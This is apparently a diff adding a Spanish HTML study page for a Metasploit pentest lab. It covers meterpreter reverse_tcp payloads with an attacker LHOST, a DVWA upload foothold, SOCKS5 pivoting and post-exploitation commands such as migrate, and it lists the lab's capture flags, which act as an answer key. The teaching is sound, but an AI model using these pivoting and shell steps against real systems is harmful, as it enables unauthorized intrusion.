@@ -1,0 +1,1126 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Metasploit Interactive Catalog - CFT Valparaíso</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Fira+Code:wght@300;400;500;600;700&family=Inter:wght@300;400;500;600;700&display=swap');
+        
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: #0b0f19;
+        }
+        .code-font {
+            font-family: 'Fira Code', monospace;
+        }
+        .neon-glow-green {
+            box-shadow: 0 0 15px rgba(16, 185, 129, 0.2);
+            text-shadow: 0 0 8px rgba(16, 185, 129, 0.4);
+        }
+        .neon-glow-cyan {
+            box-shadow: 0 0 15px rgba(6, 182, 212, 0.2);
+            text-shadow: 0 0 8px rgba(6, 182, 212, 0.4);
+        }
+        .neon-glow-red {
+            box-shadow: 0 0 15px rgba(239, 68, 68, 0.2);
+            text-shadow: 0 0 8px rgba(239, 68, 68, 0.4);
+        }
+        .terminal-scroll::-webkit-scrollbar {
+            width: 6px;
+        }
+        .terminal-scroll::-webkit-scrollbar-track {
+            background: #0d111c;
+        }
+        .terminal-scroll::-webkit-scrollbar-thumb {
+            background: #1f293d;
+            border-radius: 3px;
+        }
+        .terminal-scroll::-webkit-scrollbar-thumb:hover {
+            background: #3b82f6;
+        }
+    </style>
+</head>
+<body class="text-slate-100 min-h-screen flex flex-col">
+
+    <!-- BARRA DE NAVEGACIÓN -->
+    <header class="border-b border-slate-800 bg-slate-900/80 backdrop-blur sticky top-0 z-50 px-6 py-4 flex flex-wrap justify-between items-center">
+        <div class="flex items-center gap-3">
+            <div class="bg-gradient-to-tr from-emerald-600 to-cyan-500 p-2.5 rounded-lg shadow-lg">
+                <i data-lucide="terminal" class="w-6 h-6 text-slate-950 stroke-[2.5]"></i>
+            </div>
+            <div>
+                <h1 class="text-xl font-bold tracking-tight bg-gradient-to-r from-emerald-400 to-cyan-400 bg-clip-text text-transparent">MSF_LAB_COMPANION</h1>
+                <p class="text-[10px] text-slate-400 code-font">CFT Valparaíso - Auditoría Pentest 2026</p>
+            </div>
+        </div>
+        <div class="flex items-center gap-4 mt-4 sm:mt-0">
+            <span class="text-xs bg-slate-800 border border-slate-700 px-3 py-1.5 rounded-full flex items-center gap-2">
+                <span class="w-2.5 h-2.5 rounded-full bg-emerald-500 animate-pulse"></span>
+                Auditor: 10.50.10.99
+            </span>
+            <span class="text-xs bg-emerald-950/40 text-emerald-400 border border-emerald-800/60 px-3 py-1.5 rounded-full flex items-center gap-1.5">
+                <i data-lucide="shield-alert" class="w-3.5 h-3.5"></i>
+                Pivote: 10.50.10.10/20.10
+            </span>
+        </div>
+    </header>
+
+    <!-- CUERPO PRINCIPAL -->
+    <main class="flex-1 max-w-7xl w-full mx-auto p-4 md:p-6 grid grid-cols-1 lg:grid-cols-12 gap-6">
+
+        <!-- PANEL IZQUIERDO: SELECCIÓN DE OBJETIVOS Y TEORÍA (COL 7) -->
+        <section class="lg:col-span-7 flex flex-col gap-6">
+            
+            <!-- MAPA DE RED INTERACTIVO -->
+            <div class="bg-slate-900/60 border border-slate-800 rounded-xl p-5 backdrop-blur-sm relative overflow-hidden">
+                <div class="absolute top-0 right-0 w-32 h-32 bg-emerald-500/5 rounded-full blur-3xl pointer-events-none"></div>
+                <div class="absolute bottom-0 left-0 w-32 h-32 bg-cyan-500/5 rounded-full blur-3xl pointer-events-none"></div>
+
+                <div class="flex justify-between items-center mb-4">
+                    <h3 class="font-bold text-slate-200 flex items-center gap-2 text-sm uppercase tracking-wider">
+                        <i data-lucide="network" class="w-4 h-4 text-emerald-400"></i>
+                        Topología de Red del Laboratorio
+                    </h3>
+                    <span class="text-[10px] text-slate-500 code-font">Haz clic en un host para configurar payloads</span>
+                </div>
+
+                <!-- DIAGRAMA -->
+                <div class="grid grid-cols-1 md:grid-cols-3 gap-4 items-center relative py-2">
+                    
+                    <!-- KALI DE AUDITORÍA -->
+                    <div onclick="selectTarget('kali')" id="node-kali" class="cursor-pointer group bg-slate-950/80 border-2 border-emerald-500/80 p-4 rounded-xl hover:border-emerald-400 transition-all shadow-md relative">
+                        <span class="absolute -top-2.5 left-3 bg-emerald-950 text-emerald-400 text-[9px] px-2 py-0.5 rounded border border-emerald-800 font-bold code-font">KALI AUDITOR</span>
+                        <div class="flex items-center gap-3">
+                            <div class="p-2 bg-emerald-950 rounded-lg text-emerald-400 group-hover:scale-110 transition-transform">
+                                <i data-lucide="skull" class="w-6 h-6"></i>
+                            </div>
+                            <div>
+                                <h4 class="font-semibold text-xs text-white">kali-auditor</h4>
+                                <p class="text-[10px] code-font text-slate-400">10.50.10.99</p>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- PIVOTE (WEB/DVWA) -->
+                    <div onclick="selectTarget('web')" id="node-web" class="cursor-pointer group bg-slate-950/80 border-2 border-slate-800 p-4 rounded-xl hover:border-cyan-400 transition-all shadow-md relative">
+                        <span class="absolute -top-2.5 left-3 bg-slate-900 text-cyan-400 text-[9px] px-2 py-0.5 rounded border border-cyan-800/60 font-bold code-font">PUNTO DE PIVOTE</span>
+                        <div class="flex items-center gap-3">
+                            <div class="p-2 bg-slate-900 rounded-lg text-cyan-400 group-hover:scale-110 transition-transform">
+                                <i data-lucide="globe" class="w-6 h-6"></i>
+                            </div>
+                            <div>
+                                <h4 class="font-semibold text-xs text-white">empresa-web-publica</h4>
+                                <p class="text-[10px] code-font text-emerald-400">10.50.10.10 (DMZ)</p>
+                                <p class="text-[10px] code-font text-blue-400">10.50.20.10 (Corp)</p>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- RED INTERNA (CONTENEDORES) -->
+                    <div class="border border-dashed border-slate-700/60 bg-slate-950/30 p-3 rounded-xl flex flex-col gap-2">
+                        <span class="text-[9px] text-slate-500 font-bold tracking-wider uppercase text-center block border-b border-slate-800 pb-1">Red Interna (10.50.20.0/24)</span>
+                        
+                        <!-- FTP -->
+                        <div onclick="selectTarget('ftp')" id="node-ftp" class="cursor-pointer group bg-slate-950/80 border border-slate-800 p-2 rounded-lg hover:border-red-500/60 transition-all flex items-center justify-between text-xs">
+                            <div class="flex items-center gap-2">
+                                <i data-lucide="folder-sync" class="w-4 h-4 text-yellow-500 group-hover:scale-110 transition-transform"></i>
+                                <span class="text-slate-300 font-medium">ftp-legado</span>
+                            </div>
+                            <span class="code-font text-[9px] text-slate-400">10.50.20.30</span>
+                        </div>
+
+                        <!-- SSH -->
+                        <div onclick="selectTarget('ssh')" id="node-ssh" class="cursor-pointer group bg-slate-950/80 border border-slate-800 p-2 rounded-lg hover:border-red-500/60 transition-all flex items-center justify-between text-xs">
+                            <div class="flex items-center gap-2">
+                                <i data-lucide="key" class="w-4 h-4 text-purple-400 group-hover:scale-110 transition-transform"></i>
+                                <span class="text-slate-300 font-medium">ssh-admin</span>
+                            </div>
+                            <span class="code-font text-[9px] text-slate-400">10.50.20.40</span>
+                        </div>
+
+                        <!-- SMB -->
+                        <div onclick="selectTarget('smb')" id="node-smb" class="cursor-pointer group bg-slate-950/80 border border-slate-800 p-2 rounded-lg hover:border-red-500/60 transition-all flex items-center justify-between text-xs">
+                            <div class="flex items-center gap-2">
+                                <i data-lucide="hard-drive" class="w-4 h-4 text-indigo-400 group-hover:scale-110 transition-transform"></i>
+                                <span class="text-slate-300 font-medium">smb-archivos</span>
+                            </div>
+                            <span class="code-font text-[9px] text-slate-400">10.50.20.50</span>
+                        </div>
+
+                        <!-- DB -->
+                        <div onclick="selectTarget('db')" id="node-db" class="cursor-pointer group bg-slate-950/80 border border-slate-800 p-2 rounded-lg hover:border-red-500/60 transition-all flex items-center justify-between text-xs">
+                            <div class="flex items-center gap-2">
+                                <i data-lucide="database" class="w-4 h-4 text-red-400 group-hover:scale-110 transition-transform"></i>
+                                <span class="text-slate-300 font-medium">db-interna</span>
+                            </div>
+                            <span class="code-font text-[9px] text-slate-400">10.50.20.20</span>
+                        </div>
+
+                    </div>
+                </div>
+            </div>
+
+            <!-- MANUAL METASPLOIT INTEGRADOR (TABS) -->
+            <div class="bg-slate-900/60 border border-slate-800 rounded-xl overflow-hidden flex flex-col flex-1">
+                <!-- CABECERA TABS -->
+                <div class="flex border-b border-slate-800 bg-slate-950/50 p-1">
+                    <button onclick="switchTab('staged')" id="tab-btn-staged" class="flex-1 py-2.5 text-xs font-semibold rounded-lg text-emerald-400 border border-emerald-500/20 bg-emerald-950/20 transition-all flex items-center justify-center gap-2">
+                        <i data-lucide="layers" class="w-3.5 h-3.5"></i>
+                        Staged vs Stageless
+                    </button>
+                    <button onclick="switchTab('pivoting')" id="tab-btn-pivoting" class="flex-1 py-2.5 text-xs font-semibold rounded-lg text-slate-400 hover:text-slate-200 hover:bg-slate-900 transition-all flex items-center justify-center gap-2">
+                        <i data-lucide="shuffle" class="w-3.5 h-3.5"></i>
+                        Pivoting SOCKS5
+                    </button>
+                    <button onclick="switchTab('cheatsheet')" id="tab-btn-cheatsheet" class="flex-1 py-2.5 text-xs font-semibold rounded-lg text-slate-400 hover:text-slate-200 hover:bg-slate-900 transition-all flex items-center justify-center gap-2">
+                        <i data-lucide="book-open" class="w-3.5 h-3.5"></i>
+                        Post-Exploit Manual
+                    </button>
+                </div>
+
+                <!-- CONTENIDOS -->
+                <div class="p-5 flex-1 overflow-y-auto max-h-[380px] text-xs leading-relaxed text-slate-300">
+                    
+                    <!-- TAB 1: STAGED VS STAGELESS -->
+                    <div id="tab-staged" class="space-y-4">
+                        <h4 class="text-sm font-bold text-white flex items-center gap-2">
+                            <span class="w-1.5 h-3 bg-emerald-500 rounded-full"></span>
+                            Arquitectura de Carga Útil en Metasploit
+                        </h4>
+                        <p>
+                            Al trabajar en auditorías, la estructura de nombres del payload define cómo se cargará en la memoria del equipo comprometido. Esto es crítico al evadir firewalls o transferir payloads sobre canales estrechos.
+                        </p>
+                        <div class="grid grid-cols-1 md:grid-cols-2 gap-4 my-3">
+                            <div class="bg-slate-950 p-3 rounded-lg border border-slate-800">
+                                <span class="text-xs font-bold text-emerald-400 block mb-1 flex items-center gap-1">
+                                    <i data-lucide="split" class="w-3.5 h-3.5"></i> Staged (En etapas)
+                                </span>
+                                <p class="text-[11px] text-slate-400 mb-2">
+                                    Dividido en un <strong class="text-slate-200">Stager</strong> (pequeño cargador de código) y el <strong class="text-slate-200">Stage</strong> (payload completo, p.ej. Meterpreter).
+                                </p>
+                                <span class="code-font text-[10px] bg-slate-900 p-1.5 rounded block text-yellow-500 overflow-x-auto">
+                                    linux/x86/meterpreter/reverse_tcp
+                                </span>
+                                <p class="text-[10px] text-slate-500 mt-1">Nótese la barra diagonal adicional (`/`)</p>
+                            </div>
+                            <div class="bg-slate-950 p-3 rounded-lg border border-slate-800">
+                                <span class="text-xs font-bold text-cyan-400 block mb-1 flex items-center gap-1">
+                                    <i data-lucide="package" class="w-3.5 h-3.5"></i> Stageless (Inline / Todo-en-uno)
+                                </span>
+                                <p class="text-[11px] text-slate-400 mb-2">
+                                    Contiene todo el código ejecutable y las capacidades en un único archivo binario monolítico. No requiere descargas extra.
+                                </p>
+                                <span class="code-font text-[10px] bg-slate-900 p-1.5 rounded block text-yellow-500 overflow-x-auto">
+                                    linux/x86/meterpreter_reverse_tcp
+                                </span>
+                                <p class="text-[10px] text-slate-500 mt-1">Nótese el guion bajo (`_`)</p>
+                            </div>
+                        </div>
+                        <div class="border-l-2 border-amber-500 bg-amber-500/10 p-3 rounded">
+                            <h5 class="font-bold text-amber-400 flex items-center gap-1">
+                                <i data-lucide="alert-triangle" class="w-3.5 h-3.5"></i> Regla de Oro para el CFT Laboratorio:
+                            </h5>
+                            <p class="text-[11px] text-slate-300 mt-1">
+                                Para la subida inicial mediante la vulnerabilidad File Upload en DVWA, el payload PHP <code class="bg-slate-900 px-1 py-0.5 rounded text-emerald-400">php/meterpreter/reverse_tcp</code> es óptimo. Sin embargo, al actualizar a un Meterpreter Linux nativo en la interfaz interna, un binario ELF stageless (inline) como <code class="bg-slate-900 px-1 py-0.5 rounded text-cyan-400">linux/x86/meterpreter_reverse_tcp</code> será mucho más estable frente a firewalls de hosts.
+                            </p>
+                        </div>
+                    </div>
+
+                    <!-- TAB 2: PIVOTING -->
+                    <div id="tab-pivoting" class="hidden space-y-4">
+                        <h4 class="text-sm font-bold text-white flex items-center gap-2">
+                            <span class="w-1.5 h-3 bg-cyan-500 rounded-full"></span>
+                            Técnicas Avanzadas de Pivoting sobre SOCKS5
+                        </h4>
+                        <p>
+                            Debido a que el atacante (Kali: 10.50.10.99) no tiene conectividad hacia la Red Corporativa (10.50.20.0/24), debe establecer un túnel encriptado usando el host comprometido (DVWA: 10.50.10.10 / 10.50.20.10) como enrutador proxy.
+                        </p>
+                        
+                        <div class="bg-slate-950 p-4 rounded-lg border border-slate-800 space-y-3">
+                            <h5 class="font-semibold text-slate-200">Paso a Paso en Metasploit para Levantar el Túnel:</h5>
+                            <ol class="list-decimal list-inside space-y-2 text-slate-400">
+                                <li>
+                                    <strong class="text-slate-300">Establecer la sesión Meterpreter inicial</strong> en el servidor web de la DMZ (pata dual-homed).
+                                </li>
+                                <li>
+                                    <strong class="text-slate-300">Agregar la ruta interna</strong> al enrutamiento de Metasploit:
+                                    <span class="code-font text-[10px] bg-slate-900 p-1.5 rounded block text-emerald-400 mt-1">
+                                        meterpreter > run post/multi/manage/autoroute SUBNET=10.50.20.0 NETMASK=255.255.255.0
+                                    </span>
+                                </li>
+                                <li>
+                                    <strong class="text-slate-300">Levantar un servidor Proxy SOCKS5</strong> local en Kali para interconectar herramientas del sistema:
+                                    <span class="code-font text-[10px] bg-slate-900 p-1.5 rounded block text-cyan-400 mt-1">
+                                        msf > use auxiliary/server/socks_proxy<br>
+                                        msf > set SRVPORT 1080<br>
+                                        msf > set VERSION 5<br>
+                                        msf > run -j
+                                    </span>
+                                </li>
+                                <li>
+                                    <strong class="text-slate-300">Configurar Proxychains</strong> en Kali editando <code class="text-emerald-400">/etc/proxychains4.conf</code> para redirigir herramientas externas de consola (como Nmap, Hydra, Smbclient):
+                                    <span class="code-font text-[10px] bg-slate-900 p-1.5 rounded block text-amber-500 mt-1">
+                                        [ProxyList]<br>
+                                        socks5 127.0.0.1 1080
+                                    </span>
+                                </li>
+                            </ol>
+                        </div>
+                        
+                        <div class="bg-blue-950/40 border border-blue-900/60 p-3 rounded-lg flex gap-3 items-start">
+                            <i data-lucide="info" class="w-5 h-5 text-blue-400 flex-shrink-0 mt-0.5"></i>
+                            <p class="text-[11px] text-slate-300">
+                                <strong class="text-white">Tip de escaneo de Red Interna:</strong> Dado que SOCKS5 no soporta escaneos basados en paquetes RAW (como el escaneo SYN de Nmap por defecto), siempre debes usar el modificador <code class="text-emerald-300">-sT</code> (TCP Connect Scan) y el modificador <code class="text-emerald-300">-Pn</code> (No ping) al escanear a través de Proxychains.
+                            </p>
+                        </div>
+                    </div>
+
+                    <!-- TAB 3: CHEATSHEET -->
+                    <div id="tab-cheatsheet" class="hidden space-y-4">
+                        <h4 class="text-sm font-bold text-white flex items-center gap-2">
+                            <span class="w-1.5 h-3 bg-purple-500 rounded-full"></span>
+                            Comandos de Post-Explotación para Sistemas Comprometidos
+                        </h4>
+                        <p>
+                            Una vez obtenida una sesión Meterpreter, utiliza estos comandos rápidos para realizar recolección de información sobre el host interno y preparar el pivote:
+                        </p>
+                        <table class="w-full bg-slate-950 border border-slate-800 rounded-lg overflow-hidden text-[11px]">
+                            <thead>
+                                <tr class="bg-slate-900 text-slate-200 border-b border-slate-800 text-left">
+                                    <th class="p-2">Objetivo</th>
+                                    <th class="p-2">Comando Meterpreter</th>
+                                    <th class="p-2">Explicación</th>
+                                </tr>
+                            </thead>
+                            <tbody class="divide-y divide-slate-800/60 text-slate-400">
+                                <tr>
+                                    <td class="p-2 font-semibold text-slate-300">Reconocimiento Red</td>
+                                    <td class="p-2"><code class="text-cyan-400 code-font">ifconfig</code> o <code class="text-cyan-400 code-font">ipconfig</code></td>
+                                    <td class="p-2">Detecta tarjetas y subredes internas del host.</td>
+                                </tr>
+                                <tr>
+                                    <td class="p-2 font-semibold text-slate-300">Subir Payloads</td>
+                                    <td class="p-2"><code class="text-emerald-400 code-font">upload /local/file /tmp/file</code></td>
+                                    <td class="p-2">Transfiere scripts de escalación o binarios nativos.</td>
+                                </tr>
+                                <tr>
+                                    <td class="p-2 font-semibold text-slate-300">Acceso a Shell</td>
+                                    <td class="p-2"><code class="text-purple-400 code-font">shell</code></td>
+                                    <td class="p-2">Instancia un shell de sistema básico para ejecutar bash.</td>
+                                </tr>
+                                <tr>
+                                    <td class="p-2 font-semibold text-slate-300">Port Forwarding</td>
+                                    <td class="p-2"><code class="text-amber-400 code-font">portfwd add -l 3306 -p 3306 -r [IP]</code></td>
+                                    <td class="p-2">Mapea puertos específicos locales a hosts internos.</td>
+                                </tr>
+                                <tr>
+                                    <td class="p-2 font-semibold text-slate-300">Migración de Proceso</td>
+                                    <td class="p-2"><code class="text-cyan-400 code-font">migrate [PID]</code></td>
+                                    <td class="p-2">Se inyecta dentro de un servicio de sistema (como Apache) para ganar persistencia.</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                    </div>
+
+                </div>
+            </div>
+
+        </section>
+
+        <!-- PANEL DERECHO: INTERACTIVE CONFIGURATOR (COL 5) -->
+        <section class="lg:col-span-5 flex flex-col gap-6">
+            
+            <!-- CONSTRUCTOR DE COMANDOS PAYLOAD -->
+            <div class="bg-slate-900/60 border border-slate-800 rounded-xl p-5 backdrop-blur-sm flex flex-col justify-between">
+                <div>
+                    <h3 class="font-bold text-slate-200 flex items-center gap-2 text-sm uppercase tracking-wider mb-4">
+                        <i data-lucide="sliders" class="w-4 h-4 text-cyan-400"></i>
+                        Configurador Interactivo de Payloads
+                    </h3>
+
+                    <!-- SELECT TARGET -->
+                    <div class="space-y-4">
+                        <div>
+                            <label class="block text-xs font-semibold text-slate-400 mb-1.5">Host Objetivo (Laboratorio CFT):</label>
+                            <select id="target-host-select" onchange="onTargetSelectChange()" class="w-full bg-slate-950 border border-slate-800 rounded-lg p-2.5 text-xs text-slate-100 focus:outline-none focus:border-cyan-500">
+                                <option value="web">empresa-web-publica (10.50.10.10 / 10.50.20.10) — Web Server [DVWA]</option>
+                                <option value="ftp">empresa-ftp-legado (10.50.20.30) — FTP Server [vsftpd]</option>
+                                <option value="ssh">empresa-ssh-admin (10.50.20.40) — SSH Admin [OpenSSH]</option>
+                                <option value="smb">empresa-smb-archivos (10.50.20.50) — SMB Server [Samba]</option>
+                                <option value="db">empresa-db-interna (10.50.20.20) — MySQL Database</option>
+                            </select>
+                        </div>
+
+                        <!-- PARAMETERS: IP / PORT -->
+                        <div class="grid grid-cols-2 gap-3">
+                            <div>
+                                <label class="block text-xs font-semibold text-slate-400 mb-1.5">Kali LHOST (Atacante):</label>
+                                <input type="text" id="lhost-input" value="10.50.10.99" class="w-full bg-slate-950 border border-slate-800 rounded-lg p-2.5 text-xs code-font text-slate-100 focus:outline-none focus:border-cyan-500">
+                            </div>
+                            <div>
+                                <label class="block text-xs font-semibold text-slate-400 mb-1.5">MSF LPORT (Puerto):</label>
+                                <input type="number" id="lport-input" value="4444" class="w-full bg-slate-950 border border-slate-800 rounded-lg p-2.5 text-xs code-font text-slate-100 focus:outline-none focus:border-cyan-500">
+                            </div>
+                        </div>
+
+                        <!-- SELECT PAYLOAD FORMAT / TYPE -->
+                        <div>
+                            <label class="block text-xs font-semibold text-slate-400 mb-1.5">Tipo de Payload y Canal de Comunicación:</label>
+                            <div class="grid grid-cols-2 gap-2" id="payload-type-container">
+                                <!-- Generado de forma dinámica -->
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- SECCIÓN DE TERMINAL GENERADA -->
+                <div class="mt-5 space-y-4">
+                    <div class="border-t border-slate-800/80 pt-4">
+                        <div class="flex justify-between items-center mb-2">
+                            <span class="text-[11px] font-bold text-slate-400 tracking-wider flex items-center gap-1">
+                                <i data-lucide="terminal" class="w-3.5 h-3.5 text-emerald-400"></i> Comandos de Explotación Sugeridos
+                            </span>
+                            <button onclick="copyGeneratedCommand()" class="text-[10px] bg-slate-800 hover:bg-slate-700 text-cyan-400 hover:text-cyan-300 border border-slate-700/80 px-2.5 py-1 rounded flex items-center gap-1 transition-colors">
+                                <i data-lucide="copy" class="w-3 h-3"></i>
+                                Copiar
+                            </button>
+                        </div>
+
+                        <!-- TERMINAL BOX -->
+                        <div class="bg-slate-950 rounded-lg border border-slate-800 p-3 relative group">
+                            <div class="absolute top-2 right-2 flex gap-1.5">
+                                <span class="w-2.5 h-2.5 rounded-full bg-red-500/30"></span>
+                                <span class="w-2.5 h-2.5 rounded-full bg-yellow-500/30"></span>
+                                <span class="w-2.5 h-2.5 rounded-full bg-green-500/30"></span>
+                            </div>
+                            <pre class="text-[10.5px] text-emerald-400 code-font leading-relaxed whitespace-pre-wrap select-all max-h-[180px] overflow-y-auto terminal-scroll" id="terminal-commands-box">
+# Selecciona un host y configura para ver los comandos de explotación
+                            </pre>
+                        </div>
+                    </div>
+
+                    <!-- MÓDULO O EXPLICACIÓN DE ESTE EXPLOIT ESPECÍFICO -->
+                    <div class="bg-slate-950/50 rounded-lg p-3 border border-slate-800 text-[11px] text-slate-400" id="exploit-explanation-box">
+                        Selecciona un host arriba para conocer la vulnerabilidad asociada a la guía del pentest 2026.
+                    </div>
+                </div>
+
+            </div>
+
+        </div>
+
+    </main>
+
+    <!-- EXTRACCIÓN Y MINI-QUIZ EDUCATIVO -->
+    <section class="max-w-7xl w-full mx-auto px-4 md:px-6 pb-6 grid grid-cols-1 md:grid-cols-12 gap-6">
+        
+        <!-- TRIVIA / AUTOEVALUACIÓN (COL 7) -->
+        <div class="md:col-span-7 bg-slate-900/60 border border-slate-800 rounded-xl p-5 backdrop-blur-sm flex flex-col justify-between">
+            <div>
+                <h3 class="font-bold text-slate-200 flex items-center gap-2 text-sm uppercase tracking-wider mb-3">
+                    <i data-lucide="help-circle" class="w-4 h-4 text-purple-400"></i>
+                    Autoevaluación de Conceptos: Pivoting & Payloads
+                </h3>
+                <p class="text-xs text-slate-400 mb-4">
+                    Pon a prueba tus conocimientos sobre las configuraciones del laboratorio CFT 2026.
+                </p>
+
+                <!-- QUIZ QUESTIONS -->
+                <div class="space-y-4" id="quiz-container">
+                    <div class="space-y-2">
+                        <p class="text-xs font-semibold text-slate-300">1. ¿Por qué se debe usar el parámetro "-Pn" en Nmap al escanear a través de Proxychains SOCKS5?</p>
+                        <div class="grid grid-cols-1 gap-2">
+                            <button onclick="checkAnswer(this, 1, 0)" class="text-left bg-slate-950/80 hover:bg-slate-900 border border-slate-800 hover:border-slate-700 rounded-lg p-2.5 text-xs text-slate-400 transition-colors">
+                                A) Porque ICMP (ping) no se puede enrutar sobre canales de proxy SOCKS; el host parecerá apagado si no omitimos este paso.
+                            </button>
+                            <button onclick="checkAnswer(this, 1, 1)" class="text-left bg-slate-950/80 hover:bg-slate-900 border border-slate-800 hover:border-slate-700 rounded-lg p-2.5 text-xs text-slate-400 transition-colors">
+                                B) Para acelerar el tiempo de escaneo sobre redes corporativas gigabit.
+                            </button>
+                            <button onclick="checkAnswer(this, 1, 2)" class="text-left bg-slate-950/80 hover:bg-slate-900 border border-slate-800 hover:border-slate-700 rounded-lg p-2.5 text-xs text-slate-400 transition-colors">
+                                C) Para activar automáticamente la inyección SQL en bases de datos MySQL remotas.
+                            </button>
+                        </div>
+                    </div>
+
+                    <div class="space-y-2 pt-2 border-t border-slate-800/40">
+                        <p class="text-xs font-semibold text-slate-300">2. ¿Cuál es el puerto y el tipo de proxy por defecto que se configura para el enrutamiento Proxychains en Kali en Metasploit?</p>
+                        <div class="grid grid-cols-1 gap-2">
+                            <button onclick="checkAnswer(this, 2, 0)" class="text-left bg-slate-950/80 hover:bg-slate-900 border border-slate-800 hover:border-slate-700 rounded-lg p-2.5 text-xs text-slate-400 transition-colors">
+                                A) Proxy HTTP en el puerto 8080 del host Windows.
+                            </button>
+                            <button onclick="checkAnswer(this, 2, 1)" class="text-left bg-slate-950/80 hover:bg-slate-900 border border-slate-800 hover:border-slate-700 rounded-lg p-2.5 text-xs text-slate-400 transition-colors">
+                                B) Proxy SOCKS5 en localhost (127.0.0.1) en el puerto 1080.
+                            </button>
+                            <button onclick="checkAnswer(this, 2, 2)" class="text-left bg-slate-950/80 hover:bg-slate-900 border border-slate-800 hover:border-slate-700 rounded-lg p-2.5 text-xs text-slate-400 transition-colors">
+                                C) SOCKS4 en la IP pública 10.50.20.10 en el puerto 4444.
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            <div class="mt-4 text-[11px] text-slate-500 text-center" id="quiz-feedback">
+                Haz clic en una opción para recibir retroalimentación instantánea.
+            </div>
+        </div>
+
+        <!-- INTEGRACIÓN DE CHAT IA CON CONTEXTO (COL 5) -->
+        <div class="md:col-span-5 bg-slate-900/60 border border-slate-800 rounded-xl p-5 backdrop-blur-sm flex flex-col justify-between">
+            <div>
+                <div class="flex justify-between items-start mb-2">
+                    <h3 class="font-bold text-slate-200 flex items-center gap-2 text-sm uppercase tracking-wider">
+                        <i data-lucide="sparkles" class="text-yellow-400 animate-pulse w-4.5 h-4.5"></i>
+                        Asistente Experto IA (Gemini)
+                    </h3>
+                </div>
+                <p class="text-xs text-slate-400 mb-4 leading-relaxed">
+                    Pregunta sobre payloads, exploit-modules, inyección SQL o cómo resolver los flags de tu laboratorio CFT Valparaíso 2026.
+                </p>
+
+                <!-- CONFIGURACIÓN API KEY -->
+                <div class="bg-slate-950 border border-slate-800 p-3 rounded-lg mb-4 space-y-2">
+                    <div class="flex justify-between items-center">
+                        <label class="block text-[10px] uppercase font-bold text-slate-400">Gemini API Key</label>
+                        <a href="https://aistudio.google.com/" target="_blank" class="text-[9px] text-cyan-400 hover:underline flex items-center gap-0.5">
+                            Obtener clave <i data-lucide="external-link" class="w-2.5 h-2.5"></i>
+                        </a>
+                    </div>
+                    <div class="flex gap-2">
+                        <input type="password" id="api-key-input" placeholder="AIzaSy..." class="flex-1 bg-slate-900 border border-slate-700 rounded p-1.5 text-xs code-font text-slate-100 focus:outline-none focus:border-cyan-500">
+                        <button onclick="saveApiKey()" class="bg-emerald-600 hover:bg-emerald-500 text-slate-950 font-bold px-3 rounded text-[10px] transition-colors">
+                            Guardar
+                        </button>
+                    </div>
+                </div>
+
+                <!-- HISTORIAL DE CHAT -->
+                <div id="chat-box" class="bg-slate-950 rounded-lg border border-slate-800 p-3 h-[180px] overflow-y-auto space-y-2.5 text-[11px] terminal-scroll mb-3">
+                    <div class="text-slate-500 italic">No hay mensajes. Ingresa tu API Key de Gemini y escribe tu consulta para iniciar. El asistente conoce en profundidad la estructura de tu laboratorio en docker-compose, guías y flags de red.</div>
+                </div>
+            </div>
+
+            <!-- ENTRADA DE CHAT -->
+            <div class="flex gap-2">
+                <input type="text" id="user-query" placeholder="¿Cómo uso msfvenom para obtener RCE en el server web?" class="flex-1 bg-slate-950 border border-slate-800 rounded-lg p-2.5 text-xs text-slate-100 focus:outline-none focus:border-cyan-500" onkeydown="if(event.key === 'Enter') askGemini()">
+                <button onclick="askGemini()" class="bg-gradient-to-r from-emerald-500 to-cyan-500 hover:opacity-90 text-slate-950 font-bold px-4 rounded-lg text-xs transition-opacity flex items-center justify-center gap-1">
+                    Enviar <i data-lucide="send" class="w-3.5 h-3.5"></i>
+                </button>
+            </div>
+        </div>
+
+    </section>
+
+    <!-- MAPA DE FLAGS DEL LABORATORIO -->
+    <section class="max-w-7xl w-full mx-auto px-4 md:px-6 pb-6">
+        <div class="bg-slate-900/60 border border-slate-800 rounded-xl p-5 backdrop-blur-sm">
+            <h3 class="font-bold text-slate-200 flex items-center gap-2 text-sm uppercase tracking-wider mb-4">
+                <i data-lucide="flag" class="w-4 h-4 text-yellow-400"></i>
+                Mapa de Flags del Laboratorio (8 banderas)
+            </h3>
+            <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3">
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-emerald-400 uppercase tracking-wider">Fase 1 · Web (Recon)</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F1_ENUM_G0BUST3R_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">Gobuster descubre <code class="text-slate-400">/flag_enum.txt</code> expuesto sin autenticación.</p>
+                </div>
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-emerald-400 uppercase tracking-wider">Fase 2 · Web (RCE)</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
+                    <p class="code-font text-[10px] text-yellow-400 break-all">FLAG{F2_RCE_W3BSHELL_CFT2026}</p>
+                    <p class="text-[10px] text-slate-500 mt-1.5">RCE vía webshell PHP → <code class="text-slate-400">/flag_rce.txt</code> (fuera del webroot).</p>
+                </div>
+
+                <div class="bg-slate-950 border border-slate-800 rounded-lg p-3">
+                    <div class="flex items-center justify-between mb-1.5">
+                        <span class="text-[9px] font-bold text-cyan-400 uppercase tracking-wider">Fase 5.1 · FTP</span>
+                        <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                    </div>
